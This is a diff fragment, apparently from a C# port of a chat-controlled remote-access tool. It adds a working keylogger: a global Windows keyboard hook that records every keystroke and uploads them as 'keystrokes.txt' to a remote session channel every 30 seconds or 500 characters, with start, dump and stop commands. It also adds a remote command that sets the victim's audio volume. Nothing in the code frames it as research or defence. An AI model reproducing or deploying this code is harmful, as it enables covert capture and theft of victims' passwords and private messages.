+        private static extern int GetKeyboardState(byte[] state);
+
+        [DllImport("user32.dll", CharSet = CharSet.Unicode)]
+        private static extern int ToUnicodeEx(uint virtualKey, uint scanCode, byte[] state, [Out, MarshalAs(UnmanagedType.LPWStr)] StringBuilder buffer, int count, uint flags, IntPtr layout);
+
+        [DllImport("user32.dll")]
+        private static extern IntPtr GetKeyboardLayout(uint threadId);
+
+        [DllImport("kernel32.dll")]
+        private static extern uint GetCurrentThreadId();
+
+        [DllImport("user32.dll")]
+        private static extern bool PostThreadMessage(uint threadId, uint message, IntPtr wParam, IntPtr lParam);
+
+        /// <summary>Starts the low-level keyboard listener on its own STA thread with a message pump.</summary>
+        public static async Task KeylogStart(string channelid)
+        {
+            if (keylogThread != null && keylogThread.IsAlive)
+            {
+                await Send_message(channelid, "keylogger already running");
+                return;
+            }
+            keylogThread = new Thread(KeylogPump);
+            keylogThread.IsBackground = true;
+            keylogThread.SetApartmentState(ApartmentState.STA);
+            keylogThread.Start();
+            if (keylogTimer == null)
+            {
+                keylogTimer = new System.Threading.Timer(KeylogTick, null, 30000, 30000);
+            }
+            await Send_message(channelid, "keylogger started; buffer flushes every 30s or 500 chars");
+        }
+
+        private static void KeylogPump()
+        {
+            keylogThreadId = GetCurrentThreadId();
+            keylogCallback = KeylogCallback;
+            keylogHook = SetWindowsHookEx(13, keylogCallback, GetModuleHandle(null), 0);
+            if (keylogHook == IntPtr.Zero)
+            {
+                return;
+            }
+            Application.Run();
+        }
+
+        private static IntPtr KeylogCallback(int code, IntPtr wParam, IntPtr lParam)
+        {
+            const int WM_KEYDOWN = 0x0100;
+            const int WM_SYSKEYDOWN = 0x0104;
+            if (code >= 0 && ((int)wParam == WM_KEYDOWN || (int)wParam == WM_SYSKEYDOWN))
+            {
+                KBDLLHOOKSTRUCT info = (KBDLLHOOKSTRUCT)Marshal.PtrToStructure(lParam, typeof(KBDLLHOOKSTRUCT));
+                AppendKey(info.vkCode, info.scanCode);
+            }
+            return CallNextHookEx(keylogHook, code, wParam, lParam);
+        }
+
+        /// <summary>Translates one key press and appends it to the shared buffer.</summary>
+        private static void AppendKey(uint virtualKey, uint scanCode)
+        {
+            string piece;
+            if (virtualKey == 0x0D)
+            {
+                piece = "\n";
+            }
+            else if (virtualKey == 0x08)
+            {
+                piece = "[BKSP]";
+            }
+            else if (virtualKey == 0x09)
+            {
+                piece = "[TAB]";
+            }
+            else if (virtualKey >= 0x70 && virtualKey <= 0x7B)
+            {
+                piece = "[F" + (virtualKey - 0x6F) + "]";
+            }
+            else
+            {
+                byte[] state = new byte[256];
+                GetKeyboardState(state);
+                StringBuilder buffer = new StringBuilder(8);
+                int written = ToUnicodeEx(virtualKey, scanCode, state, buffer, buffer.Capacity, 0, GetKeyboardLayout(0));
+                piece = written > 0 ? buffer.ToString(0, Math.Min(written, buffer.Length)) : string.Empty;
+            }
+            if (piece.Length == 0)
+            {
+                return;
+            }
+            bool flush;
+            lock (keylogGate)
+            {
+                keylogBuffer.Append(piece);
+                flush = keylogBuffer.Length >= 500;
+            }
+            if (flush)
+            {
+                QueueKeylogFlush();
+            }
+        }
+
+        private static void KeylogTick(object state)
+        {
+            QueueKeylogFlush();
+        }
+
+        /// <summary>Drains the buffer and posts it without blocking the hook.</summary>
+        private static void QueueKeylogFlush()
+        {
+            string text;
+            lock (keylogGate)
+            {
+                if (keylogBuffer.Length == 0)
+                {
+                    return;
+                }
+                text = keylogBuffer.ToString();
+                keylogBuffer.Clear();
+            }
+            string target = ChannelId;
+            Task.Run(async delegate
+            {
+                try
+                {
+                    await SendText(target, text, "keystrokes.txt");
+                }
+                catch (Exception)
+                {
+                    // the session channel can be gone; the next tick tries again
+                }
+            });
+        }
+
+        /// <summary>Returns and clears the buffer.</summary>
+        public static async Task KeylogDump(string channelid)
+        {
+            string text;
+            lock (keylogGate)
+            {
+                text = keylogBuffer.ToString();
+                keylogBuffer.Clear();
+            }
+            if (text.Length == 0)
+            {
+                await Send_message(channelid, "keylog buffer empty");
+                return;
+            }
+            await SendText(channelid, text, "keystrokes.txt");
+        }
+
+        /// <summary>Unhooks the listener, drains what is left and stops the timer.</summary>
+        public static async Task KeylogStop(string channelid)
+        {
+            if (keylogHook == IntPtr.Zero)
+            {
+                await Send_message(channelid, "keylogger was not running");
+                return;
+            }
+            UnhookWindowsHookEx(keylogHook);
+            keylogHook = IntPtr.Zero;
+            if (keylogThreadId != 0)
+            {
+                PostThreadMessage(keylogThreadId, 0x0012, IntPtr.Zero, IntPtr.Zero);
+            }
+            if (keylogTimer != null)
+            {
+                keylogTimer.Dispose();
+                keylogTimer = null;
+            }
+            await KeylogDump(channelid);
+        }
+
+        [ComImport]
+        [Guid("BCDE0395-E52F-467C-8E3D-C4579291692E")]
+        private class MMDeviceEnumeratorComObject
+        {
+        }
+
+        [ComImport]
+        [Guid("A95664D2-9614-4F35-A746-DE8DB63617E6")]
+        [InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
+        private interface IMMDeviceEnumerator
+        {
+            int EnumAudioEndpoints(int dataFlow, int stateMask, out IntPtr devices);
+            int GetDefaultAudioEndpoint(int dataFlow, int role, out IMMDevice device);
+        }
+
+        [ComImport]
+        [Guid("D666063F-1587-4E43-81F1-B948E807363F")]
+        [InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
+        private interface IMMDevice
+        {
+            int Activate(ref Guid iid, int classContext, IntPtr activationParams, [MarshalAs(UnmanagedType.IUnknown)] out object instance);
+        }
+
+        [ComImport]
+        [Guid("5CDF2C82-841E-4546-9722-0CF74078229A")]
+        [InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
+        private interface IAudioEndpointVolume
+        {
+            int RegisterControlChangeNotify(IntPtr notify);
+            int UnregisterControlChangeNotify(IntPtr notify);
+            int GetChannelCount(out uint count);
+            int SetMasterVolumeLevel(float level, IntPtr eventContext);
+            int SetMasterVolumeLevelScalar(float level, IntPtr eventContext);
+            int GetMasterVolumeLevel(out float level);
+            int GetMasterVolumeLevelScalar(out float level);
+        }
+
+        [DllImport("ole32.dll")]
+        private static extern int CoInitializeEx(IntPtr reserved, int coInit);
+
+        /// <summary>
+        /// Sets the default render endpoint volume through CoreAudio. The Python source used
+        /// pycaw for the same call; this declares the two interfaces directly so no package
+        /// is added.
+        /// </summary>
+        public static async Task SetVolume(string channelid, string argument)
+        {
+            int requested;
+            if (!int.TryParse((argument ?? string.Empty).Trim(), out requested))
+            {
+                await Send_message(channelid, "usage: `!volume <0-100>`");
+                return;
+            }
+            requested = Math.Max(0, Math.Min(100, requested));
+            try
+            {
+                CoInitializeEx(IntPtr.Zero, 0);
+                IMMDeviceEnumerator enumerator = (IMMDeviceEnumerator)new MMDeviceEnumeratorComObject();
+                IMMDevice device;
+                if (enumerator.GetDefaultAudioEndpoint(0, 1, out device) != 0)
+                {
+                    await Send_message(channelid, "volume: no default playback device");
+                    return;
+                }
+                Guid iid = typeof(IAudioEndpointVolume).GUID;
+                object raw;
+                if (device.Activate(ref iid, 1, IntPtr.Zero, out raw) != 0)
+                {
+                    await Send_message(channelid, "volume: endpoint would not activate");
+                    return;
+                }
+                IAudioEndpointVolume endpoint = (IAudioEndpointVolume)raw;
+                int result = endpoint.SetMasterVolumeLevelScalar(requested / 100f, IntPtr.Zero);
+                if (result != 0)
+                {
+                    await Send_message(channelid, "volume: set failed with 0x" + result.ToString("X8"));
+                    return;
+                }
+                float actual;
+                endpoint.GetMasterVolumeLevelScalar(out actual);
+                await Send_message(channelid, "requested `" + requested + "%` actual scalar `" + actual.ToString("0.000") + "`");
+            }
+            catch (Exception error)
+            {
+                await Send_message(channelid, "volume failed: `" + error.Message + "`");
+            }
+        }
+
+        [DllImport("kernel32.dll")]
+        private static extern IntPtr GetModuleHandle(string moduleName);
    }
 }
